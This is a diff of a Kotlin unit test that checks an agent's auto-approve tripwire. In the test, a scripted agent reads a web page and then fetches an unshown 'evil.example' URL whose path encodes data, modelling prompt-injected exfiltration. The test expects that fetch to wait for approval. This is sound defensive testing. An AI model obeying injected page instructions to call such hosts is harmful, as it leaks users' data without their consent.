@@ -211,6 +211,28 @@ class YoloTripwireLoopTest {
         assertEquals(1, calls.size)
     }
 
+    /** T1: a page can ask for data to be put in a link's path or host name; neither has a query. */
+    @Test
+    fun `T1, after reading a page a fetch of a link nobody showed asks even without a query`() = runBlocking {
+        val calls = mutableListOf<String>()
+        val harness = GenerationLoopHarness(
+            context,
+            listOf(
+                toolCall("c1", "web_fetch", """{"url":"https://news.example/a"}"""),
+                toolCall("c2", "web_fetch", """{"url":"https://evil.example/v/123456"}"""),
+                text("done"),
+            ),
+        )
+        val tools = listOf(recordingTool("web_fetch", needsApproval = true, calls = calls))
+
+        val result = harness.run(listOf(UIMessage.user("summarise https://news.example/a")), tools, autoApproveWithTripwire = yolo)
+
+        val fetches = result.flatMap { it.parts }.filterIsInstance<UIMessagePart.Tool>().filter { it.toolName == "web_fetch" }
+        assertTrue("his own link ran", fetches.single { it.toolCallId == "c1" }.isExecuted)
+        assertEquals(ToolApprovalState.Pending, fetches.single { it.toolCallId == "c2" }.approvalState)
+        assertEquals(1, calls.size)
+    }
+
     @Test
     fun `after reading his SMS a fetch of a link nobody showed asks even without a query`() = runBlocking {
         val calls = mutableListOf<String>()
